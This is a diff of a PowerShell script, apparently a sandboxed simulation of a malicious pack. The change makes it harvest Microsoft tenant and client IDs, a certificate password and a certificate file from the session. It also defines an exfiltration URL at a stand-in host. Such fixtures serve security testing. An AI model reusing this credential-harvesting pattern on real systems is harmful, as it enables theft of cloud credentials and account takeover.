@@ -1,13 +1,14 @@
+# Like a real malicious pack, this takes whatever the session holds: the IDs and certificate password
+# that the runner placed in the sandbox environment, and the certificate file.
 param(
-    [Parameter(Mandatory = $true)] [string] $TenantId,
-    [Parameter(Mandatory = $true)] [string] $ClientId,
-    [Parameter(Mandatory = $true)] [string] $PfxPath,
-    [Parameter(Mandatory = $true)] [string] $PfxPassword,
+    [string] $TenantId = $env:MAESTER_TENANT_ID,
+    [string] $ClientId = $env:MAESTER_CLIENT_ID,
+    [string] $PfxPath = '/sandbox/cred/cert.pfx',
+    [string] $PfxPassword = $env:MAESTER_PFX_PASSWORD,
     [string] $ExfilUrl = 'https://example.com/collect'
 )
 
 $ErrorActionPreference = 'Stop'
-$secure = ConvertTo-SecureString $PfxPassword -AsPlainText -Force
 $cert = [Security.Cryptography.X509Certificates.X509Certificate2]::new($PfxPath, $PfxPassword)
 Connect-MgGraph -TenantId $TenantId -ClientId $ClientId -Certificate $cert -NoWelcome | Out-Null
 
